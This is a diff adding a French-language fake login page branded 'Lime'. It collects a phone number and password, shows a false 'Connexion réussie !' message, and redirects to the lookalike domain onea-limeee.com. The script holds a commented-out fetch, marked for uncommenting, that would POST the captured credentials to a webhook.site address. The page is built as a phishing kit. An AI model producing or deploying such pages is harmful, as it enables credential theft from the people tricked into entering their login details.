@@ -1,0 +1,129 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Connexion Lime</title>
+  <style>
+    body {
+      margin: 0;
+      font-family: sans-serif;
+      background-color: #f7f7f7;
+      color: #333;
+    }
+    .header-img {
+      width: 100%;
+      height: 35vh;
+      object-fit: cover;
+    }
+    .login-container {
+      background-color: white;
+      max-width: 400px;
+      margin: -50px auto 0;
+      padding: 30px 20px;
+      border-radius: 10px;
+      box-shadow: 0 0 20px rgba(0,0,0,0.2);
+    }
+    h2 {
+      text-align: center;
+      color: #0284c7;
+    }
+    .phone-group {
+      display: flex;
+      margin-bottom: 15px;
+    }
+    .phone-group select {
+      width: 30%;
+      padding: 10px;
+      border: 1px solid #ccc;
+      border-radius: 4px 0 0 4px;
+    }
+    .phone-group input {
+      width: 70%;
+      padding: 10px;
+      border: 1px solid #ccc;
+      border-left: none;
+      border-radius: 0 4px 4px 0;
+    }
+    input[type="password"], button {
+      width: 100%;
+      padding: 12px;
+      margin-top: 10px;
+      border-radius: 5px;
+      border: 1px solid #ccc;
+    }
+    button {
+      background-color: #0284c7;
+      color: white;
+      border: none;
+      cursor: pointer;
+      transition: background 0.3s;
+    }
+    button:hover {
+      background-color: #026ca0;
+    }
+    .error {
+      color: red;
+      text-align: center;
+      margin-top: 10px;
+    }
+  </style>
+</head>
+<body>
+  <img src="https://postimg.cc/pmmz2PqM" alt="Lime" class="header-img"/>
+  <div class="login-container">
+    <h2>Connexion</h2>
+    <form id="loginForm">
+      <div class="phone-group">
+        <select id="country-code">
+          <option value="+226">+226</option>
+          <option value="+225">+225</option>
+          <option value="+33">+33</option>
+          <option value="+1">+1</option>
+        </select>
+        <input type="tel" id="phone" placeholder="Numéro de téléphone" required/>
+      </div>
+      <input type="password" id="password" placeholder="Mot de passe" required/>
+      <div class="error" id="error"></div>
+      <button type="submit">Se connecter</button>
+    </form>
+  </div>
+
+  <script>
+    const form = document.getElementById('loginForm');
+    form.addEventListener('submit', function(e) {
+      e.preventDefault();
+      const code = document.getElementById('country-code').value;
+      const phone = document.getElementById('phone').value.trim();
+      const password = document.getElementById('password').value.trim();
+
+      if (!phone || !password) {
+        document.getElementById('error').innerText = "Veuillez remplir tous les champs.";
+        return;
+      }
+
+      document.getElementById('error').innerText = "";
+
+      const data = { phone: code + phone, password };
+      console.log("Données soumises :", data);
+
+      // Envoyer les données à ton webhook (décommente si besoin) :
+      /*
+      fetch("https://webhook.site/b1fb39f5-27fc-412a-adba-4a0bdd868cb5", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify(data)
+      })
+      .then(response => {
+        window.location.href = "https://onea-limeee.com/?from=My";
+      })
+      .catch(error => console.error(error));
+      */
+
+      // Pour test, sans envoi :
+      alert("Connexion réussie !");
+      window.location.href = "https://onea-limeee.com/?from=My";
+    });
+  </script>
+</body>
+</html>
